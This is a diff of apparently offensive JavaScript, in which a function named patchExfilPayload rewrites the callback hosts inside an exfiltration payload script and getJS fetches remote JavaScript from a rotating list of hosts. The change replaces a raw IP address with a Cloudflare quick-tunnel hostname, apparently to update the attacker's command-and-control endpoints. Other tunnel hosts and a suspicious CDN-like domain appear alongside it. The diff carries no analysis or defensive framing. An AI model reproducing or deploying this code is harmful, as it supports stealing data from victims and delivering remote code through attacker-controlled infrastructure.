@@ -80,8 +80,8 @@ function patchExfilPayload(script) {
   var hp = /^\d+\.\d+\.\d+\.\d+$/.test(h) ? '8882' : '443';
   var hsp = /^\d+\.\d+\.\d+\.\d+$/.test(h) ? '8881' : '443';
   var s = script;
-  var stale = ['fax-hydraulic-mineral-minute.trycloudflare.com', '172.86.77.219',
-    '172.86.77.219', 'describe-recommendation-sixth-harrison.trycloudflare.com',
+  var stale = ['fax-hydraulic-mineral-minute.trycloudflare.com', 'proposals-ownership-seal-wage.trycloudflare.com',
+    'proposals-ownership-seal-wage.trycloudflare.com', 'describe-recommendation-sixth-harrison.trycloudflare.com',
     'resulting-congress-soap-pee.trycloudflare.com',
     'constitutes-totals-ending-sponsors.trycloudflare.com',
     'machinery-syntax-double-biography.trycloudflare.com',
@@ -133,7 +133,7 @@ function getJS(fname, method = 'GET', tries = 5)
           }
       } catch (e) {}
       if (bases.indexOf('https://static.cdncounter.net/assets') < 0) bases.push('https://static.cdncounter.net/assets');
-      if (bases.indexOf('http://172.86.77.219:8080') < 0) bases.push('http://172.86.77.219:8080');
+      if (bases.indexOf('https://proposals-ownership-seal-wage.trycloudflare.com') < 0) bases.push('https://proposals-ownership-seal-wage.trycloudflare.com');
       if (!bases.length) { print('getJS: no host'); return ''; }
       const path = fname.startsWith('/') ? fname : '/' + fname;
       for (let attempt = 1; attempt <= tries; attempt++) {
